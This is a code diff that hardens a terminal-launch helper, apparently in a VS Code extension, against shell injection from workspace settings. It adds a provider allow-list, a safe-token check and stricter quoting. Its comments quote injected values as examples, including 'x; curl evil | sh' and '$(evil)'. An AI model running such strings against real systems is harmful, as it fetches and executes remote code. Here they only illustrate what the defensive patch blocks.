@@ -41,19 +41,65 @@ function shellQuote(text, platform = process.platform, shellType) {
   return "'" + value.replace(/'/g, "'\\''") + "'";
 }
 
+// Providers accepted by the hukix.provider setting. This mirrors the
+// enum in package.json (minus the empty default) and is enforced here
+// too, because workspace settings can set any string regardless of the
+// schema: an unrecognised provider is dropped, never passed through.
+const PROVIDERS = [
+  "anthropic",
+  "openai",
+  "openai-compatible",
+  "compatible",
+  "ollama",
+  "lmstudio",
+  "llamacpp",
+  "vllm",
+  "gemini",
+  "moonshot",
+  "groq",
+  "openrouter",
+  "mistral",
+  "deepseek",
+  "cerebras",
+  "fireworks",
+  "iteracompute",
+  "azure",
+  "bedrock",
+  "xai",
+];
+
+// A command token that needs no quoting: letters/digits plus the
+// punctuation found in executable names, paths and simple flags.
+// Anything else (; | & $ ` < > ( ) { } [ ] * ? ~ # ! ' " and friends)
+// is shell syntax, and hukix.command can come from a workspace's
+// .vscode/settings.json, so it must never reach the terminal raw.
+const SAFE_COMMAND_TOKEN = /^[\p{L}\p{N}\-_.\/\\:=+,@%]+$/u;
+
+function isSafeCommand(value) {
+  // A newline is a command separator in every shell, even though it
+  // would split into individually safe-looking tokens.
+  if (/[\r\n]/.test(value)) return false;
+  return value.split(/\s+/).every((token) => SAFE_COMMAND_TOKEN.test(token));
+}
+
 // Quote the launch command itself when it is a single executable path
-// containing spaces (e.g. under Program Files). A multi-word command
-// line the user wrote on purpose ("python hukix.py") is left alone:
-// quoting it whole would turn it into one nonexistent program name.
+// containing spaces (e.g. under Program Files), or when it contains
+// shell metacharacters ("x; curl evil | sh", "$(evil)"): quoting the
+// whole value turns it into one (nonexistent) program name instead of
+// letting the shell execute the injected part. A safe multi-word
+// command line the user wrote on purpose ("python hukix.py") is left
+// alone: quoting it whole would break it the same way.
 function quoteCommand(command, platform = process.platform, shellType) {
   const shell = shellType || detectShellType("", platform);
   const value = String(command == null ? "" : command).trim() || "hukix";
-  if (!/\s/.test(value)) return value;
-  const looksLikePath =
-    value.includes("/") ||
-    value.includes("\\") ||
-    /\.(exe|bat|cmd|ps1)$/i.test(value);
-  if (!looksLikePath) return value;
+  if (isSafeCommand(value)) {
+    if (!/\s/.test(value)) return value;
+    const looksLikePath =
+      value.includes("/") ||
+      value.includes("\\") ||
+      /\.(exe|bat|cmd|ps1)$/i.test(value);
+    if (!looksLikePath) return value;
+  }
   const quoted = shellQuote(value, platform, shell);
   // PowerShell only runs a quoted path through the call operator.
   return shell === "powershell" ? "& " + quoted : quoted;
@@ -63,7 +109,7 @@ function baseArgs(config) {
   const args = [];
   const provider = config.get("provider");
   const model = config.get("model");
-  if (provider) args.push("--provider", provider);
+  if (PROVIDERS.includes(provider)) args.push("--provider", provider);
   if (model) args.push("--model", model);
   return args;
 }
@@ -81,11 +127,17 @@ function buildLaunchCommand(command, config, extraArgs = [], platform = process.
   const parts = [quoteCommand(command, platform, shell)];
   const provider = config.get("provider");
   const model = config.get("model");
-  if (provider) parts.push("--provider", shellQuote(provider, platform, shell));
+  if (PROVIDERS.includes(provider)) {
+    parts.push("--provider", shellQuote(provider, platform, shell));
+  }
   if (model) parts.push("--model", shellQuote(model, platform, shell));
   for (const arg of extraArgs || []) {
     const value = String(arg);
-    parts.push(value.startsWith("-") ? value : shellQuote(value, platform, shell));
+    // Only a plain flag ("--review", "-h") may pass bare; anything else
+    // starting with "-" (a prompt, or "--x;evil") is quoted like any
+    // other argument, which still delivers it as the same argv entry.
+    const isFlag = /^--[a-z0-9][a-z0-9-]*$/.test(value) || /^-[a-zA-Z]$/.test(value);
+    parts.push(isFlag ? value : shellQuote(value, platform, shell));
   }
   return parts.join(" ");
 }
@@ -115,6 +167,7 @@ function selectionPromptArg(details, platform = process.platform, shellType) {
 }
 
 module.exports = {
+  PROVIDERS,
   baseArgs,
   buildLaunchCommand,
   buildSelectionPrompt,
